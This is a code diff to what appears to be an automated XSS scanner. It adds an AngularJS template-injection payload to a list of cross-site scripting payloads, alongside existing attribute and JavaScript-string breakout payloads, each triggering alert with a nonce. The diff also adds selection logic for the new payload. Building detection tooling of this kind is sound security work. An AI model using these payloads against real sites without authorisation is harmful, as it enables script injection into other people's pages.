@@ -16,6 +16,10 @@ BASE_PAYLOADS = {
     "html_attribute_single": "'><img src=x onerror=alert(\"__PROWL_NONCE__\")>",
     "js_single": "';alert(\"__PROWL_NONCE__\");//",
     "js_double": '\";alert(\'__PROWL_NONCE__\');//',
+    # AngularJS client-side template injection. Pages that HTML-encode the
+    # input but render it inside an ng-app region still evaluate {{...}};
+    # AngularJS 1.6+ has no expression sandbox, so this runs alert(nonce).
+    "angular_template": "{{constructor.constructor('alert(\"__PROWL_NONCE__\")')()}}",
 }
 MAX_ATTEMPTS = 8
 CONTEXTS = frozenset({"html_text", "html_attribute", "javascript", "css", "url_attribute"})
@@ -79,6 +83,8 @@ def xss_trace(cell: dict, proof: dict, *, technique: str, variant: str,
                           str(row.get("variant") or "base")) for row in attempts
               if isinstance(row, dict)}
     choices: list[tuple[str, str]] = []
+    if proof.get("angular_scope_reflection") is True:
+        choices.append(("angular_template", "base"))
     if "html_text" in contexts:
         choices.extend([("html_body_svg", "base"), ("html_body", "mixed_case")])
     if "html_attribute" in contexts:
